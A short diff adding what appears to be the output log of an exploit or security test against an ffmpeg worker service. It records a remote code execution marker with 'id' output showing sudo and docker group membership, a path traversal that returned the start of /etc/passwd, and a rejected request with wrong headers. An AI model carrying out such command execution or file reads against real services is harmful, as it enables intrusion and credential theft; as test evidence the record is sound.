@@ -1,0 +1,5 @@
+listener=172.31.2.11:33130
+processStatus=200 processBody={"data":"uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\n"}
+marker=FFMPEG_WORKER_RCE
+traversalStatus=200 passwdPrefix={"data":"root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbi
+wrongHeadersStatus=401 wrongHeadersBody={"error":"Unauthorized"}
